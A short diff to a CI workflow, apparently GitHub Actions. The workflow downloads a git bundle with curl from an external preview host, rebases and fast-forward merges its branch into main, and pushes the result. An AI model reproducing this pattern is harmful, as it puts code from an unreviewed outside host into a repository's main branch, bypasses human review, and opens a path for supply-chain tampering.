@@ -19,8 +19,10 @@ jobs:
           set -euo pipefail
           curl -fsSL https://mcp-aio-5639ks-preview.freebuff.site/r64.bundle -o /tmp/r64.bundle
           git fetch /tmp/r64.bundle refs/heads/r64-patch:refs/heads/r64-patch
+          git checkout r64-patch
+          git rebase main
           git checkout main
           git merge --ff-only r64-patch
-          git log --oneline -2
+          git log --oneline -3
       - name: Push the commit to main
         run: git push origin HEAD:main
